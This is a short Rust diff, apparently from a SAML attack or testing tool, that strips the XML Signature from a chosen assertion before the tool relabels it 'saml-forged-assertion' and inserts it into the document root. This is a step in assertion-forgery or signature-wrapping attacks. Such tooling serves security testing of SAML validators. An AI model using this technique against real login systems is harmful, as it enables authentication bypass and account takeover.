@@ -82,6 +82,9 @@ pub(super) fn apply(
             .first()
             .copied()
         {
+            if let Some(signature) = crypto::child(&document, assertion, DSIG_NS, "Signature") {
+                document.remove_child(assertion, signature);
+            }
             reassign_id(&mut document, assertion, "saml-forged-assertion");
         }
         document.replace_child(document.root(), forged, root);
